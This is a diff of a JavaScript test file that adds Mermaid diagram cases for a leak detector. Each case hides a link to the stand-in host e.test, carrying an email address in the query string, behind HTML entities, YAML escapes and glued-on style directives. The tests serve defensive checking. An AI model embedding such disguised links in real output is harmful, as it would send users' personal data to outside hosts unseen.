@@ -186,6 +186,10 @@ describe('a figure Mermaid draws with a leaking address is a diagram the check r
     // (the whole answer removed); it is removed as a diagram, read once.
     ['G10: a directive glued on a style line, a code in the scheme', `flowchart LR\n  A["style:#%%{x #${125};%% y}%%https:#47;/e.test/?e=first_last@shop-example.net"] --> B[Done]`],
     ['G8: a reference with no semicolon and a code in the token', `flowchart LR\n  A["x;style:#url(y) &#104t;tp://e.test/?d=48#49;51623 s 1623"] --> B[Done]`],
+    // The generated labels (seed -277608614): YAML decodes a named escape (`\n` is a line break), so the title draws the
+    // email whole, where a reading that drops the backslash reads `shop-example.netn`.
+    ['H1: a named YAML escape after the email (a title)', `---\ntitle: "\\x68ttp://e.test/?e=${EMAIL}\\n"\n---\nflowchart LR\n  A --> B`],
+    ['H1: the same with \\t', `---\ntitle: "\\x68ttp://e.test/?e=${EMAIL}\\tx"\n---\nflowchart LR\n  A --> B`],
   ])('%s', async (_, source) => {
     const lines = await drawnLines(source)
     expect(lines, 'Mermaid draws it').not.toBeNull()
